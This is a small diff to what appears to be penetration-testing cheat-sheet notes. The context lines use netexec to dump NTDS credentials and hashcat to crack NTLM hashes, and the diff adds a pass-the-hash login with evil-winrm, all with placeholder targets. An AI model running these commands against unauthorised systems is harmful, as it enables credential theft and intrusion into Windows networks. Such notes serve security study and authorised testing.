@@ -100,3 +100,7 @@ netexec smb <TARGET IP> -u <USERNAME> -p <PASSWORD> -M ntdsutil
 sudo hashcat -m 1000 <HASH OR HASH FILE> <WORDLIST>
 ```
 
+#### Passing the hash attack using `evil-winrm`
+```bash
+evil-winrm -i <TARGET IP> -u <USERNAME> -H <HASH TO PASS>
+```
